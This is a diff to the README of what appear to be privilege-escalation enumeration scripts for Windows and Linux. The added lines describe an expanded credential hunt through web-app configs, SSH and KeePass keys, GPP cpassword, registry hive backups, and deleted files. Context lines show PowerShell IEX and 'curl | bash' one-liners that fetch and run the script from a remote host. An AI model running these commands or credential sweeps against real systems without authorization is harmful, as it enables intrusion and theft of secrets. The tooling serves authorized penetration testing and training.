@@ -59,7 +59,12 @@ $Deep=$true; IEX(New-Object Net.WebClient).DownloadString('http://<IP>/cheat-enu
 - **N** — writable `%PATH%` dirs (tagged profile-local vs system-wide), plus phantom/missing DLLs via PE import-table parsing (`$Deep`)
 - **R** — DPAPI credential/masterkey blobs
 - **S** — 127.0.0.1-only listeners, resolved to their owning account (only non-you listeners are flagged as targets); plus installed-software inventory with versions for `searchsploit`
-- **Q / A** — PS history, transcripts (+ policy output dir), unattend/sysprep, PuTTY, autologon password; `$Deep` adds the full config/registry/event-log/Wi-Fi/Import-Clixml crawl
+- **Q / A** — fast pass: PS history, transcripts (+ policy output dir), unattend/sysprep, PuTTY, autologon. `$Deep` adds the credential hunt:
+  - **web-app config files** — `config.php`, `wp-config.php`, `db_config.php`, `LocalSettings.php`, `.env`, `web.config`, `appsettings.json`, `settings.py`, `parameters.yml`, … (wildcard name patterns across xampp/wamp/inetpub/laragon/etc). Every match is **listed by path**, with its DB-cred lines (`dbpass`/`dbuser`/`hash`/`salt`) pulled out. `-Depth 5` keeps it to app-root configs, not every plugin's `settings.php`
+  - **by-hand file checklist** — key/cred files (`.kdbx`/`.ppk`/`.pem`/`.git-credentials`/`id_rsa`), cred-named notes on Desktop/Documents/Downloads, per-user `ConsoleHost_history.txt`, unattend/sysprep answer files, GPP `cpassword` (Groups.xml/etc, incl. a DC's SYSVOL), readable SAM/SYSTEM/SECURITY hive backups
+  - **targeted registry** — autologon, PuTTY, VNC, SNMP community (no HKLM-wide `password` sweep — that just dumps COM class names)
+  - **Wi-Fi** profile names, **Import-Clixml** PSCredential files
+  - **Recycle Bin** — parses each `$I` metadata file → original filename + deletion time → points at the matching `$R` content file
 - **T** — HiveNightmare, PrintNightmare, CVE-2020-0668 vehicle preconditions; prints OS build + last hotfix for offline `wesng`
 
 Ends with a best-first summary of which cards fired.
@@ -91,7 +96,10 @@ curl -s http://<IP>/cheat-enum.sh | bash -s -- --deep
 - **`[CRON]`** — writable script a root cron runs, writable cron dirs, PATH hijack in crontab
 - **`[PASSWD]` / `[SHADOW]`** — writable passwd/shadow/sudoers, readable shadow, inline hashes in passwd, readable `/var/backups` + `/etc/{shadow,passwd}-` backup copies
 - **`[NFS]` / `[LOGROTATE]` / `[TMUX]`** — no_root_squash exports; logrotate version **and a writable log it rotates** (the logrotten precondition); root tmux socket
-- **`[CREDS]`** — SSH keys, shell history, **secrets in process command lines** (`/proc/*/cmdline`: `password=`/`token=`, DB `-p` passwords); `--deep` adds the config/log/world-writable crawl
+- **`[CREDS]`** — fast pass: SSH keys, shell history, **secrets in process command lines** (`/proc/*/cmdline`: `password=`/`token=`, DB `-p` passwords). `--deep` adds the credential hunt:
+  - **web-app config files** — `config.php`, `wp-config.php`, `db_config.php`, `LocalSettings.php`, `.env`, `settings.py`, `parameters.yml`, `application.properties`, `web.config`, … (same wildcard name patterns as Windows) across `/var/www`, `/srv`, `/usr/share/nginx`, `/opt`, `/home`, `/var/lib/tomcat*`, nginx/apache conf dirs — **listed by path** with DB-cred lines pulled
+  - root-owned **world-writable files**, world-writable dirs, `.bak`/`.old` files, creds in `/var/log` (adm-style)
+  - **Trash** (the Linux recycle bin) — reads each `.trashinfo` → original path + deletion date → points at the content file under `files/`
 - **`[CONTAINER]` / `[K8S]`** — container/cgroup detection + readable k8s service-account token
 - **Package inventory** (`--deep`) — `dpkg`/`rpm` name+version dump for offline CVE matching (`linux-exploit-suggester`), mirroring the Windows software inventory
 
